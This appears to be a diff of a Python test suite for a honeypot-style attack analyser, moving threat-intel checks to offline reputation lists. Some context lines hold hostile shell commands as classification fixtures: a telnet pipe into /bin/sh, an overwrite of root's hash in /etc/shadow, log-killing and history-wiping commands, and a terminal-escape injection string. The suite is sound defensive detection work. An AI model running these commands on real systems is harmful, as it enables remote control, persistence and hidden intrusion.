@@ -1498,55 +1498,70 @@ def test_report_and_threshold_tuning():
     assert cell("a|b\nc`d") == "a\\|b c'd"   # textul atacatorului nu strica tabelul
 
 
-def test_intel_results_stay_in_memory():
-    from intel import IntelStore, MAX_TEXT
-    store = IntelStore(max_items=3)
-    now = datetime(2026, 12, 7, 10, 0, tzinfo=timezone.utc)
-    good = {"kind": "ip", "value": "45.155.205.233",
-            "sources": {"abuseipdb": {"score": 100, "reports": 523}, "lists": {"firehol_level1": True},
-                        "greynoise": {"classification": "malicious", "tags": ["SSH Bruteforcer", {"x": 1}]},
-                        "otx": {"pulses": "x" * 5000}}}
-    bad = [{"kind": "ip", "value": "192.168.1.5", "sources": {}},           # privat: nu se cauta
-           {"kind": "ip", "value": "fe80::1%eth0", "sources": {}},
-           {"kind": "file", "value": "x", "sources": {}},
-           {"kind": "ip", "value": "8.8.8.8", "sources": {"Rau Nume": {}}},
-           {"kind": "ip", "value": "8.8.4.4", "sources": {"a": "nu e dict"}}, "nu e dict"]
-    assert store.merge([good] + bad, now) == (1, 6)
-    saved = store.get("ip", "45.155.205.233")["sources"]
-    assert saved["greynoise"]["tags"] == ["SSH Bruteforcer"] and len(saved["otx"]["pulses"]) == MAX_TEXT
-    # ce e de cautat: nimic cautat azi; dupa 24 de ore, din nou
-    candidates = [{"kind": "ip", "value": "45.155.205.233"}, {"kind": "ip", "value": "10.0.0.1"},
-                  {"kind": "url", "value": "http://45.155.205.233/x.arm7"}, {"kind": "ip", "value": "45.155.205.233"}]
-    assert store.pending(candidates, now) == [{"kind": "url", "value": "http://45.155.205.233/x.arm7"}]
-    assert len(store.pending(candidates, now + timedelta(hours=25))) == 2
-    # memoria e marginita: cele mai vechi pleaca
-    for n in range(4):
-        store.merge([{"kind": "url", "value": f"http://a/{n}", "sources": {}}], now)
-    assert store.get("ip", "45.155.205.233") is None and len(store.items) == 3
+def test_offline_reputation_lists():
+    import time
+    import reputation
+    from reputation import Reputation, parse_line
+    from texts import terminal_safe
+    assert parse_line("1.2.3.0/24 ; SBL123") == (4, 16909056, 16909311)
+    assert parse_line("1.2.3.4-1.2.3.9")[1:] == (16909060, 16909065) and parse_line("1.2.3.9-1.2.3.4") is None
+    assert parse_line("# FireHOL") is None and parse_line("nu e ip") is None
+    assert parse_line("0.0.0.0/0") is None and parse_line("224.0.0.0/3") is None   # prea larg: greseala in lista
+    with tempfile.TemporaryDirectory() as folder:
+        def write(name, text):
+            with open(os.path.join(folder, name), "w", encoding="utf-8") as handle:
+                handle.write(text)
+        write("firehol_level1.netset", "# FireHOL\n45.155.205.0/24\n10.0.0.0/8\n2a01:4f8:c0c::/48\n")
+        write("blocklist_de.txt", "45.155.205.233\n80.82.77.33   # raportat si el\n")
+        write("scanner-shodan.txt", "80.82.77.33\n")
+        write("NU MERGE.txt", "8.8.8.8\n")
+        write("notite.md", "8.8.8.8\n")
+        changes = []
+        lists = Reputation(folder, recheck=0, on_change=lambda: changes.append(1))
+        lists.load()
+        assert lists.status() == {"lists": 2, "scanners": 1, "entries": 6}
+        assert lists.check("45.155.205.233") == {"listed_in": ["blocklist_de", "firehol_level1"], "actor": None}
+        assert lists.check("80.82.77.33") == {"listed_in": ["blocklist_de"], "actor": "shodan"}
+        assert lists.check("2a01:4f8:c0c::5")["listed_in"] == ["firehol_level1"]
+        assert lists.check("8.8.8.8") == {"listed_in": [], "actor": None}
+        assert lists.check("10.1.2.3") is None and lists.check("nu e ip") is None   # doar IP-uri de pe internet
+        # fisierul schimbat se reciteste singur, pe un fir separat
+        write("blocklist_de.txt", "8.8.8.8\n")
+        lists.refresh()
+        for _ in range(500):
+            if not lists.loading:
+                break
+            time.sleep(0.01)
+        assert lists.check("8.8.8.8")["listed_in"] == ["blocklist_de"] and len(changes) == 2
 
-    # in engine: scanerul confirmat (FCrDNS) iese din blocklist si e "benign" in fisa lui
-    engine = Engine(SqliteStorage(":memory:", None, None), cache_seconds=0)
-    when = datetime(2026, 12, 7, 10, 0, tzinfo=timezone.utc)
-    root = {"username": "root", "password": "root", "success": True}
-    engine.ingest([full(ip="45.155.205.233", when=when, credentials=root),
-                   full(ip="80.82.77.33", when=when, credentials=root),
-                   full(ip="192.168.1.9", when=when, credentials=root)])
-    pending = engine.intel_pending(10)
-    assert [item["value"] for item in pending] == ["45.155.205.233", "80.82.77.33"]   # fara IP-ul privat
-    assert pending[0]["block"] is True and pending[0]["rules"] == ["login_success"]
-    shodan = {"kind": "ip", "value": "80.82.77.33",
-              "sources": {"fcrdns": {"hostname": "sky.census.shodan.io", "verified": True, "actor": "shodan"}}}
-    assert engine.intel_results([shodan]) == (1, 0)
-    assert [ip for ip, _ in engine.blocklist()] == ["45.155.205.233", "192.168.1.9"]
-    profile = engine.attacker("80.82.77.33")
-    assert (profile["classification"], profile["actor"]) == ("benign", "shodan")
-    assert profile["intel"]["benign_actor"] == "shodan" and profile["intel"]["listed_in"] == []
-    assert engine.attacker("45.155.205.233")["intel"] is None
-    # GreyNoise "benign" conteaza la fel; "malicious" nu
-    from intel import benign_actor
-    assert benign_actor({"greynoise": {"classification": "benign", "name": "Shadowserver"}}) == "Shadowserver"
-    assert benign_actor({"greynoise": {"classification": "malicious", "name": "unknown"}}) is None
-    assert benign_actor({"fcrdns": {"verified": False, "actor": "shodan"}}) is None
+        # in engine: scanerul din scanner-shodan.txt e "benign" si iese din blocklist
+        engine = Engine(SqliteStorage(":memory:", None, None), cache_seconds=0)
+        when = datetime(2026, 12, 7, 10, 0, tzinfo=timezone.utc)
+        root = {"username": "root", "password": "root", "success": True}
+        engine.ingest([full(ip=ip, when=when, credentials=root) for ip in ("45.155.205.233", "80.82.77.33", "192.168.1.9")])
+        assert [ip for ip, _ in engine.blocklist()] == ["45.155.205.233", "80.82.77.33", "192.168.1.9"]
+        engine.reputation = Reputation(folder, on_change=engine.lists_changed)
+        engine.reputation.load()
+        assert [ip for ip, _ in engine.blocklist()] == ["45.155.205.233", "192.168.1.9"]
+        profile = engine.attacker("80.82.77.33")
+        assert (profile["classification"], profile["actor"]) == ("benign", "shodan")
+        assert engine.attacker("45.155.205.233")["reputation"] == {"listed_in": ["firehol_level1"], "actor": None}
+        assert engine.attacker("192.168.1.9")["reputation"] is None
+
+    # fara liste si fara baza ASN: nimic de spus; cu ASN, retelele Censys / Shadowserver sunt cercetare
+    saved = reputation.asn_available, reputation.asn_lookup
+    try:
+        reputation.asn_available = lambda: False
+        assert Reputation(os.path.join(folder, "lipsa")).check("8.8.8.8") is None
+        reputation.asn_available = lambda: True
+        reputation.asn_lookup = lambda ip: {"asn": 398324, "as_org": "CENSYS-ARIN-01"}
+        assert Reputation(os.path.join(folder, "lipsa")).check("8.8.8.8") == {"listed_in": [], "actor": "censys"}
+    finally:
+        reputation.asn_available, reputation.asn_lookup = saved
+
+    # textul atacatorului nu ajunge cu ESC / \r / bidi in docker logs
+    assert terminal_safe("wget x\x1b]0;pwned\x07\r\u202e") == "wget x\\x1b]0;pwned\\x07\\r\\u202e"
+    assert terminal_safe("a" * 400) == "a" * 300 + "..."
 
 
 def storage_order(attack, tricky, other_format):
@@ -1626,6 +1641,7 @@ def test_journey_typology():
         (["telnet 203.0.113.5 4444 | /bin/sh | telnet 203.0.113.5 4445"], "remote_control", "CRITICAL"),
         (["sed -i 's/^root:[^:]*:/root:$1$xyz$abcdefgh:/' /etc/shadow"], "persistence", "CRITICAL"),
         (["killall -9 syslogd klogd; ln -sf /dev/null ~/.ash_history; export HISTSIZE=0"], "covers_tracks", "HIGH"),
+        (["export histsize=0"], "covers_tracks", "HIGH"),   # command_counts e cu litere mici
         (["killall -9 mirai sora kinsing; pkill -f xmrig"], "competitor_killer", "HIGH"),
         (["cat /etc/hostapd.conf"], "data_thief", "HIGH"),
         (["whoami"] * 8, "recon", "LOW"),
@@ -1772,7 +1788,7 @@ if __name__ == "__main__":
         test_metrics_for_prometheus, test_every_new_rule_is_complete,
         test_persistence_needs_a_write, test_miners_and_new_accounts, test_variables_are_expanded,
         test_ipv6_zone_is_rejected, test_session_score, test_command_counts, test_one_command_many_rules,
-        test_report_and_threshold_tuning, test_intel_results_stay_in_memory,
+        test_report_and_threshold_tuning, test_offline_reputation_lists,
         test_tool_checks_are_not_downloads, test_cowrie_import, test_journey_typology,
         test_journey_hybrid_and_training, test_journey_in_profile_and_engine,
     ]
